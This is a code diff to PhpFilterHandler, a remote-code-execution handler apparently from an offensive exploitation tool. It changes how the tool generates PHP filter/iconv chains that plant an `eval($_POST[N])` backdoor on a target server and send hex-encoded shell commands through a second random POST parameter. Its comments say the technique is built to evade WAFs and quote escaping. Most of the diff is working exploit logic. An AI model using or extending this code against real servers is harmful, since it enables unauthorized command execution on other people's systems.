@@ -539,8 +539,10 @@ class PhpFilterHandler(BaseRceHandler):
     - ``POST[N]`` = PHP code with ``chr()``-based markers (quote-free)
     - ``POST[M]`` = hex-encoded shell command
 
-    This avoids long iconv chains (which can corrupt on Windows/old
-    PHP) and quote-escaping issues (magic_quotes, WAF).
+    Both N and M are random integers in 100-999 to avoid collisions
+    with the target application's own parameters.  This avoids long
+    iconv chains (which can corrupt on Windows/old PHP) and
+    quote-escaping issues (magic_quotes, WAF).
     """
 
     EXEC_FUNCS = ['passthru', 'system', 'shell_exec', 'exec']
@@ -623,15 +625,14 @@ class PhpFilterHandler(BaseRceHandler):
     def _build_eval_chain(self):
         """Build the shortest possible eval iconv chain.
 
-        Tries ``<?php eval($_POST[N]);//?>`` with keys 0-9 and
-        trailing-space padding until a base64-safe variant is found.
+        Tries ``<?php eval($_POST[N]);//?>`` with random keys in
+        100-999 and trailing-space padding until a base64-safe
+        variant is found.
         """
         from lib.php_wrapper import build_iconv_chain
 
-        first = random.randint(0, 9)
-        keys = [first] + [i for i in range(10) if i != first]
-
-        for key in keys:
+        for _ in range(900):
+            key = random.randint(100, 999)
             for pad in range(20):
                 sp = ' ' * pad
                 php_code = (
@@ -646,8 +647,10 @@ class PhpFilterHandler(BaseRceHandler):
                     continue
                 self._filter_chain = chain
                 self._eval_key = str(key)
-                others = [i for i in range(10) if i != key]
-                self._cmd_key = str(random.choice(others))
+                cmd_key = key
+                while cmd_key == key:
+                    cmd_key = random.randint(100, 999)
+                self._cmd_key = str(cmd_key)
                 self.logger.debug(
                     f'eval chain built (eval_key={key}, '
                     f'cmd_key={self._cmd_key}, pad={pad})')
